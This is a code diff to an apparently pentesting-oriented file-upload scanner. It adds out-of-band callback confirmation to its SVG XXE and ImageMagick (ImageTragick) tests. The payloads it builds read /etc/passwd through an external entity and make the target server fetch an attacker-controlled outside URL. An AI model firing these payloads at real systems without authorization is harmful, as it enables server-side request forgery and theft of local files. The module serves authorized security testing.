@@ -133,7 +133,9 @@ def make_polyglot_gif_php() -> bytes:
 def make_svg_xxe(oob_domain: str = None) -> bytes:
     """SVG with XXE payload."""
     if oob_domain:
-        xxe_entity = f'<!ENTITY xxe SYSTEM "http://{oob_domain}/svg-xxe">'
+        target = (str(oob_domain) if str(oob_domain).startswith("http")
+                  else f"http://{oob_domain}/svg-xxe")
+        xxe_entity = f'<!ENTITY xxe SYSTEM "{target}">'
         xxe_ref = "&xxe;"
     else:
         xxe_entity = '<!ENTITY xxe SYSTEM "file:///etc/passwd">'
@@ -410,17 +412,23 @@ def test_zip_slip(url: str, session: requests.Session):
                         endpoint, filename, r.text[:200])
 
 
-def test_imagemagick(url: str, session: requests.Session, oob_domain: str = None):
+def test_imagemagick(url: str, session: requests.Session, oob_domain: str = None,
+                     oob=None):
     """Test ImageTragick (CVE-2016-3714) via MVG/MSL upload."""
     print(f"\033[1;35m[*] ImageMagick test: {url}\033[0m")
 
     mvg_payload = make_imagemagick_mvg()
+    token = None
+    if oob is not None:
+        token = oob.token("imagemagick")
+        target = oob.url(token)
+    elif oob_domain:
+        target = f"https://{oob_domain}/imagemagick"
 
-    # With OOB domain, modify to trigger HTTP request
-    if oob_domain:
+    if oob is not None or oob_domain:
         mvg_payload = f"""push graphic-context
 viewbox 0 0 640 480
-image over 0,0 0,0 'https://{oob_domain}/imagemagick'
+image over 0,0 0,0 '{target}'
 pop graphic-context""".encode()
 
     # Various ImageMagick vector formats
@@ -445,15 +453,26 @@ pop graphic-context""".encode()
                 finding("MEDIUM",
                         f"ImageMagick processing error — potential {label} vector",
                         url, filename, body[:200])
-            if oob_domain:
+            if oob_domain and oob is None:
                 print(f"   [OOB] ImageMagick payload sent — check {oob_domain}")
+    if oob is not None:
+        hit = oob.wait(token, timeout=10)
+        if hit:
+            finding("CRITICAL", "ImageMagick SSRF confirmed via OOB", url,
+                    "MVG image fetch", repr(hit)[:400])
 
 
-def test_svg_xxe_upload(url: str, session: requests.Session, oob_domain: str = None):
+def test_svg_xxe_upload(url: str, session: requests.Session,
+                        oob_domain: str = None, oob=None):
     """Upload SVG with XXE payload."""
     print(f"\033[1;35m[*] SVG XXE upload: {url}\033[0m")
 
-    svg_payload = make_svg_xxe(oob_domain)
+    token = None
+    if oob is not None:
+        token = oob.token("svg-xxe")
+        svg_payload = make_svg_xxe(oob.url(token))
+    else:
+        svg_payload = make_svg_xxe(oob_domain)
 
     for filename in ["image.svg", "photo.svg", "icon.svg"]:
         r = try_upload(url, session, filename, svg_payload, "image/svg+xml")
@@ -463,13 +482,17 @@ def test_svg_xxe_upload(url: str, session: requests.Session, oob_domain: str = N
             if re.search(r"root:.*:0:0", body):
                 finding("CRITICAL", "SVG XXE: /etc/passwd contents in response",
                         url, filename, body[:500])
-            elif oob_domain:
+            elif oob_domain and oob is None:
                 print(f"   [OOB] SVG XXE payload sent — check {oob_domain}")
-                finding("MEDIUM", "SVG XXE upload accepted — check OOB for file read",
-                        url, filename, r.text[:200])
-            else:
+            elif oob is None:
                 finding("LOW", "SVG upload accepted — test for XXE manually",
                         url, filename, r.text[:200])
+
+    if oob is not None:
+        hit = oob.wait(token, timeout=10)
+        if hit:
+            finding("CRITICAL", "SVG XXE confirmed via OOB", url,
+                    "SVG external entity", repr(hit)[:400])
 
 
 # ─────────────────────────────────────────────────────────
@@ -477,7 +500,7 @@ def test_svg_xxe_upload(url: str, session: requests.Session, oob_domain: str = N
 # ─────────────────────────────────────────────────────────
 
 def run(targets: List[str], auth_token: str = None, oob_domain: str = None,
-        upload: str = None):
+        upload: str = None, oob=None):
     """State-changing module: requires an explicit --upload config.
 
     {
@@ -546,8 +569,8 @@ def run(targets: List[str], auth_token: str = None, oob_domain: str = None,
             test_polyglot_upload(url, session)
             test_path_traversal_upload(url, session)
             test_zip_slip(url, session)
-            test_imagemagick(url, session, oob_domain=oob_domain)
-            test_svg_xxe_upload(url, session, oob_domain=oob_domain)
+            test_imagemagick(url, session, oob_domain=oob_domain, oob=oob)
+            test_svg_xxe_upload(url, session, oob_domain=oob_domain, oob=oob)
 
     return FINDINGS
 
